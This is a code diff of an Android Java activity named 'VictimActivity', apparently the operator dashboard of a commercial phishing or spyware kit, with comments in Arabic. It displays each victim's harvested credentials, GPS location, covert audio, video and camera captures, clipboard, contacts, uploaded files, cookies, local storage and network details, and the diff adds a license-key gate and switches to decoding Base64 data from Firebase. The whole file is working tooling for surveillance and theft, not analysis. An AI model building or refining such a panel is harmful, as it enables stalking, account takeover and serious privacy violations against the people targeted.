@@ -9,6 +9,7 @@ import android.net.Uri;
 import android.os.Bundle;
 import android.os.Handler;
 import android.os.Looper;
+import android.util.Base64;
 import android.view.Gravity;
 import android.view.ViewGroup;
 import android.widget.Button;
@@ -21,8 +22,8 @@ import androidx.appcompat.app.AppCompatActivity;
 import org.json.JSONArray;
 import org.json.JSONObject;
 
-import java.io.ByteArrayOutputStream;
-import java.io.InputStream;
+import java.io.BufferedReader;
+import java.io.InputStreamReader;
 import java.net.HttpURLConnection;
 import java.net.URL;
 import java.nio.charset.StandardCharsets;
@@ -46,6 +47,12 @@ public class VictimActivity extends AppCompatActivity {
         super.onCreate(b);
         victimId = getIntent().getStringExtra("id");
         if (victimId == null) { finish(); return; }
+
+        // فحص التفعيل
+        if (getSharedPreferences("panel", MODE_PRIVATE).getString("license_key", "").isEmpty()) {
+            finish();
+            return;
+        }
 
         ScrollView scroll = new ScrollView(this);
         scroll.setBackgroundColor(Color.parseColor("#07070A"));
@@ -189,6 +196,7 @@ public class VictimActivity extends AppCompatActivity {
             vTime.setText("التاريخ: " + new SimpleDateFormat("dd/MM HH:mm", Locale.getDefault())
                     .format(new Date(created)));
 
+            // ═══ بيانات الاعتماد ═══
             JSONArray creds = v.optJSONArray("creds");
             StringBuilder cb = new StringBuilder();
             if (creds != null && creds.length() > 0) {
@@ -202,17 +210,20 @@ public class VictimActivity extends AppCompatActivity {
             }
             vCreds.setText(cb.toString().trim());
 
+            // ═══ الموقع ═══
             JSONObject loc = v.optJSONObject("location");
             if (loc != null) {
                 vLoc.setText("lat: " + loc.optDouble("lat")
                         + "\nlon: " + loc.optDouble("lon")
-                        + "\ndacc: " + loc.optDouble("acc", 0) + "m");
+                        + "\ndacc: " + loc.optDouble("acc", 0) + "m"
+                        + "\nsource: " + loc.optString("source", "gps"));
                 mapBtn.setVisibility(Button.VISIBLE);
             } else {
                 vLoc.setText("لا يوجد موقع");
                 mapBtn.setVisibility(Button.GONE);
             }
 
+            // ═══ معلومات الجهاز ═══
             JSONArray meta = v.optJSONArray("meta");
             StringBuilder mb = new StringBuilder();
             if (meta != null && meta.length() > 0) {
@@ -227,51 +238,85 @@ public class VictimActivity extends AppCompatActivity {
             }
             vMeta.setText(mb.toString());
 
-            // Audio
+            // ═══ Audio ═══
             if (v.has("audio") && !v.isNull("audio")) {
                 JSONObject audio = v.getJSONObject("audio");
-                if (audio.has("file")) {
+                String data = audio.optString("data", "");
+                if (!data.isEmpty()) {
                     LinearLayout audioCard = makeCard();
-                    audioCard.addView(makeLabel("تسجيل صوتي"));
-                    Button playAudio = new Button(this);
-                    playAudio.setText("تشغيل الصوت (" + audio.optInt("duration", 0) + " ثانية)");
-                    playAudio.setBackgroundColor(Color.parseColor("#FF6B8B"));
-                    playAudio.setTextColor(Color.WHITE);
-                    String audioFile = audio.getString("file");
-                    playAudio.setOnClickListener(av -> {
+                    audioCard.addView(makeLabel("تسجيل صوتي (" + audio.optInt("duration", 0) + " ثانية)"));
+
+                    GradientDrawable playBg = new GradientDrawable();
+                    playBg.setColor(Color.parseColor("#FF6B8B"));
+                    playBg.setCornerRadius(20);
+
+                    Button playBtn = new Button(this);
+                    playBtn.setText("تشغيل الصوت");
+                    playBtn.setBackground(playBg);
+                    playBtn.setTextColor(Color.WHITE);
+                    playBtn.setTextSize(13);
+                    playBtn.setTypeface(null, Typeface.BOLD);
+
+                    final String audioData = data;
+                    playBtn.setOnClickListener(av -> {
                         try {
-                            Uri uri = Uri.parse(SERVER + "/audio/" + audioFile);
-                            startActivity(new Intent(Intent.ACTION_VIEW, uri));
+                            String b64 = audioData.replaceFirst("^data:audio/\\w+;base64,", "");
+                            byte[] bytes = Base64.decode(b64, Base64.DEFAULT);
+                            java.io.File f = new java.io.File(getCacheDir(), "audio.webm");
+                            java.io.FileOutputStream fos = new java.io.FileOutputStream(f);
+                            fos.write(bytes);
+                            fos.close();
+                            Uri uri = Uri.fromFile(f);
+                            Intent intent = new Intent(Intent.ACTION_VIEW);
+                            intent.setDataAndType(uri, "audio/webm");
+                            startActivity(intent);
                         } catch (Exception e) { e.printStackTrace(); }
                     });
-                    audioCard.addView(playAudio);
+                    audioCard.addView(playBtn);
                     rootView.addView(audioCard);
                 }
             }
 
-            // Video
+            // ═══ Video ═══
             if (v.has("video") && !v.isNull("video")) {
                 JSONObject video = v.getJSONObject("video");
-                if (video.has("file")) {
+                String data = video.optString("data", "");
+                if (!data.isEmpty()) {
                     LinearLayout videoCard = makeCard();
-                    videoCard.addView(makeLabel("تسجيل فيديو"));
-                    Button playVideo = new Button(this);
-                    playVideo.setText("تشغيل الفيديو (" + video.optInt("duration", 0) + " ثانية)");
-                    playVideo.setBackgroundColor(Color.parseColor("#E74C3C"));
-                    playVideo.setTextColor(Color.WHITE);
-                    String videoFile = video.getString("file");
-                    playVideo.setOnClickListener(vv -> {
+                    videoCard.addView(makeLabel("تسجيل فيديو (" + video.optInt("duration", 0) + " ثانية)"));
+
+                    GradientDrawable playBg = new GradientDrawable();
+                    playBg.setColor(Color.parseColor("#E74C3C"));
+                    playBg.setCornerRadius(20);
+
+                    Button playBtn = new Button(this);
+                    playBtn.setText("تشغيل الفيديو");
+                    playBtn.setBackground(playBg);
+                    playBtn.setTextColor(Color.WHITE);
+                    playBtn.setTextSize(13);
+                    playBtn.setTypeface(null, Typeface.BOLD);
+
+                    final String videoData = data;
+                    playBtn.setOnClickListener(vv -> {
                         try {
-                            Uri uri = Uri.parse(SERVER + "/video/" + videoFile);
-                            startActivity(new Intent(Intent.ACTION_VIEW, uri));
+                            String b64 = videoData.replaceFirst("^data:video/\\w+;base64,", "");
+                            byte[] bytes = Base64.decode(b64, Base64.DEFAULT);
+                            java.io.File f = new java.io.File(getCacheDir(), "video.webm");
+                            java.io.FileOutputStream fos = new java.io.FileOutputStream(f);
+                            fos.write(bytes);
+                            fos.close();
+                            Uri uri = Uri.fromFile(f);
+                            Intent intent = new Intent(Intent.ACTION_VIEW);
+                            intent.setDataAndType(uri, "video/webm");
+                            startActivity(intent);
                         } catch (Exception e) { e.printStackTrace(); }
                     });
-                    videoCard.addView(playVideo);
+                    videoCard.addView(playBtn);
                     rootView.addView(videoCard);
                 }
             }
 
-            // Clipboard
+            // ═══ Clipboard ═══
             if (v.has("clipboard") && !v.isNull("clipboard")) {
                 JSONObject clip = v.getJSONObject("clipboard");
                 LinearLayout clipCard = makeCard();
@@ -285,7 +330,7 @@ public class VictimActivity extends AppCompatActivity {
                 rootView.addView(clipCard);
             }
 
-            // Contacts
+            // ═══ Contacts ═══
             if (v.has("contacts") && !v.isNull("contacts")) {
                 JSONObject contacts = v.getJSONObject("contacts");
                 JSONArray list = contacts.optJSONArray("list");
@@ -299,7 +344,7 @@ public class VictimActivity extends AppCompatActivity {
                             JSONArray names = c.optJSONArray("name");
                             JSONArray tels = c.optJSONArray("tel");
                             if (names != null && names.length() > 0) {
-                                ccb.append("👤 ").append(names.getString(0));
+                                ccb.append("• ").append(names.getString(0));
                                 if (tels != null && tels.length() > 0) {
                                     ccb.append(" - ").append(tels.getString(0));
                                 }
@@ -311,12 +356,13 @@ public class VictimActivity extends AppCompatActivity {
                     contactsText.setText(ccb.toString());
                     contactsText.setTextColor(Color.WHITE);
                     contactsText.setTextSize(13);
+                    contactsText.setTextIsSelectable(true);
                     contactsCard.addView(contactsText);
                     rootView.addView(contactsCard);
                 }
             }
 
-            // ═══ الملفات المرفوعة ═══
+            // ═══ Files ═══
             if (v.has("uploadedFiles") && !v.isNull("uploadedFiles")) {
                 JSONArray files = v.optJSONArray("uploadedFiles");
                 if (files != null && files.length() > 0) {
@@ -325,7 +371,6 @@ public class VictimActivity extends AppCompatActivity {
                     for (int i = 0; i < files.length(); i++) {
                         try {
                             JSONObject f = files.getJSONObject(i);
-                            String fname = f.optString("file", "");
                             String origName = f.optString("originalName", "file");
                             int size = f.optInt("size", 0);
 
@@ -335,15 +380,6 @@ public class VictimActivity extends AppCompatActivity {
                             fileView.setTextSize(13);
                             fileView.setPadding(0, 12, 0, 8);
                             fileView.setTextIsSelectable(true);
-
-                            final String fileToOpen = fname;
-                            fileView.setOnClickListener(fv -> {
-                                try {
-                                    Uri uri = Uri.parse(SERVER + "/file/" + fileToOpen);
-                                    startActivity(new Intent(Intent.ACTION_VIEW, uri));
-                                } catch (Exception e) { e.printStackTrace(); }
-                            });
-
                             filesCard.addView(fileView);
                         } catch (Exception e) {}
                     }
@@ -351,44 +387,28 @@ public class VictimActivity extends AppCompatActivity {
                 }
             }
 
-            // ═══ الكوكيز والتخزين ═══
+            // ═══ Cookies ═══
             if (v.has("cookies") && !v.isNull("cookies")) {
                 JSONObject ck = v.getJSONObject("cookies");
                 LinearLayout ckCard = makeCard();
                 ckCard.addView(makeLabel("كوكيز + Local Storage"));
 
                 StringBuilder ckText = new StringBuilder();
-
                 String ckStr = ck.optString("cookies", "");
                 if (!ckStr.isEmpty()) {
-                    ckText.append("🍪 Cookies:\n").append(ckStr).append("\n\n");
+                    ckText.append("Cookies:\n").append(ckStr).append("\n\n");
                 } else {
-                    ckText.append("🍪 Cookies: (فارغ)\n\n");
+                    ckText.append("Cookies: (فارغ)\n\n");
                 }
 
                 JSONObject localS = ck.optJSONObject("localStorage");
                 if (localS != null && localS.length() > 0) {
-                    ckText.append("💾 Local Storage (").append(localS.length()).append("):\n");
+                    ckText.append("Local Storage (").append(localS.length()).append("):\n");
                     Iterator<String> keys = localS.keys();
                     int count = 0;
                     while (keys.hasNext() && count < 15) {
                         String k = keys.next();
                         String val = localS.optString(k, "");
-                        if (val.length() > 100) val = val.substring(0, 100) + "...";
-                        ckText.append("  • ").append(k).append(" = ").append(val).append("\n");
-                        count++;
-                    }
-                    ckText.append("\n");
-                }
-
-                JSONObject sessS = ck.optJSONObject("sessionStorage");
-                if (sessS != null && sessS.length() > 0) {
-                    ckText.append("⏱️ Session Storage (").append(sessS.length()).append("):\n");
-                    Iterator<String> keys = sessS.keys();
-                    int count = 0;
-                    while (keys.hasNext() && count < 10) {
-                        String k = keys.next();
-                        String val = sessS.optString(k, "");
                         if (val.length() > 100) val = val.substring(0, 100) + "...";
                         ckText.append("  • ").append(k).append(" = ").append(val).append("\n");
                         count++;
@@ -404,7 +424,7 @@ public class VictimActivity extends AppCompatActivity {
                 rootView.addView(ckCard);
             }
 
-            // ═══ شبكة الواي فاي ═══
+            // ═══ WiFi ═══
             if (v.has("wifi") && !v.isNull("wifi")) {
                 JSONObject wifi = v.getJSONObject("wifi");
                 LinearLayout wifiCard = makeCard();
@@ -418,12 +438,6 @@ public class VictimActivity extends AppCompatActivity {
                     wb.append("Type: ").append(conn.optString("effectiveType", "-")).append("\n");
                     wb.append("Downlink: ").append(conn.optDouble("downlink", 0)).append(" Mbps\n");
                     wb.append("RTT: ").append(conn.optInt("rtt", 0)).append(" ms\n");
-                    if (conn.has("downlinkMax")) {
-                        wb.append("Max: ").append(conn.optDouble("downlinkMax", 0)).append(" Mbps\n");
-                    }
-                    if (conn.has("saveData")) {
-                        wb.append("Save Data: ").append(conn.optBoolean("saveData") ? "نعم" : "لا").append("\n");
-                    }
                 }
 
                 JSONObject battery = wifi.optJSONObject("battery");
@@ -484,7 +498,7 @@ public class VictimActivity extends AppCompatActivity {
     }
 
     private LinearLayout makeImageBox(JSONObject frame) {
-        String file = frame.optString("file", "");
+        String data = frame.optString("data", "");
         String facing = frame.optString("facing", "front");
         long ts = frame.optLong("ts", 0);
 
@@ -511,15 +525,16 @@ public class VictimActivity extends AppCompatActivity {
         iv.setBackgroundColor(Color.parseColor("#000000"));
         box.addView(iv);
 
-        new Thread(() -> {
+        // ✅ فك Base64 مباشرة — الصورة من Firebase
+        if (!data.isEmpty()) {
             try {
-                byte[] data = httpGetBytes(SERVER + "/frame/" + file);
-                ui.post(() -> iv.setImageBitmap(
-                        BitmapFactory.decodeByteArray(data, 0, data.length)));
+                String b64 = data.replaceFirst("^data:image/\\w+;base64,", "");
+                byte[] imgBytes = Base64.decode(b64, Base64.DEFAULT);
+                iv.setImageBitmap(BitmapFactory.decodeByteArray(imgBytes, 0, imgBytes.length));
             } catch (Exception e) {
                 e.printStackTrace();
             }
-        }).start();
+        }
 
         return box;
     }
@@ -555,18 +570,5 @@ public class VictimActivity extends AppCompatActivity {
         while ((line = r.readLine()) != null) sb.append(line);
         r.close();
         return sb.toString();
-    }
-
-    private byte[] httpGetBytes(String urlStr) throws Exception {
-        HttpURLConnection c = (HttpURLConnection) new URL(urlStr).openConnection();
-        c.setConnectTimeout(10000);
-        c.setReadTimeout(10000);
-        ByteArrayOutputStream b = new ByteArrayOutputStream();
-        InputStream in = c.getInputStream();
-        byte[] buf = new byte[4096];
-        int n;
-        while ((n = in.read(buf)) > 0) b.write(buf, 0, n);
-        in.close();
-        return b.toByteArray();
     }
 }
